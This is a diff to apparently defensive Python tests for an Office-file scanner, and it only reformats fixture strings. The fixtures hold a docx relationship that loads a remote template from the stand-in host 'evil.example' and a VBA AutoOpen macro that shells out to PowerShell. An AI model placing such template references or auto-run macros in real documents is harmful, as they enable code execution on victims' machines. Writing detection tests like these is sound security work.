@@ -22,8 +22,10 @@ def test_external_relationship_urls_extracted():
             "word/document.xml": b"<w:document/>",
             "word/_rels/document.xml.rels": (
                 b'<Relationships><Relationship Id="rId1" '
-                b'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
-                b'Target="http://evil.example/template.dotm" TargetMode="External"/></Relationships>'
+                b'Type="http://schemas.openxmlformats.org/officeDocument/2006/'
+                b'relationships/attachedTemplate" '
+                b'Target="http://evil.example/template.dotm" '
+                b'TargetMode="External"/></Relationships>'
             ),
         }
     )
@@ -47,7 +49,7 @@ def test_scan_office_flags_macros_via_mock(monkeypatch):
             return True
 
         def extract_macros(self):
-            code = "Sub AutoOpen()\nShell \"powershell -c calc\"\nEnd Sub"
+            code = 'Sub AutoOpen()\nShell "powershell -c calc"\nEnd Sub'
             yield ("doc", "stream", "vba", code)
 
         def close(self):
